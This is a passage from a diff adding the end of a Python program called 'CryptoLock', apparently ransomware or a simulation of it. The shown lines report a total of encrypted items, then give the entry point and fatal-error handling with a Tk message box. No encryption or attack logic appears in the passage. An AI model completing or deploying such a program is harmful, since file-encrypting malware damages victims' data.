+    show_final_window(total_encrypted)
+
+# ════════════════════════════════════════════════════════════
+# 10. PUNTO DE ENTRADA
+# ════════════════════════════════════════════════════════════
+
+if __name__ == "__main__":
+    try:
+        main()
+    except Exception as e:
+        # Captura cualquier error catastrófico para dejar rastro en el log
+        log.critical(f"ERROR FATAL NO CONTROLADO: {e}")
+        log.critical(traceback.format_exc())
+        
+        # En modo producción, quizás quieras mostrar un messagebox si Tk está disponible
+        if HAS_TK:
+            try:
+                root = tk.Tk()
+                root.withdraw()
+                messagebox.showerror(
+                    "CryptoLock - Error Fatal", 
+                    f"Ocurrió un error inesperado:\n\n{e}\n\nRevisa el log en la carpeta TEMP."
+                )
+                root.destroy()
+            except:
+                pass
+        
+        # Pausa para ver el error si se ejecuta desde consola
+        if sys.stdin and not sys.stdout.closed:
+            input("Presione ENTER para salir...")
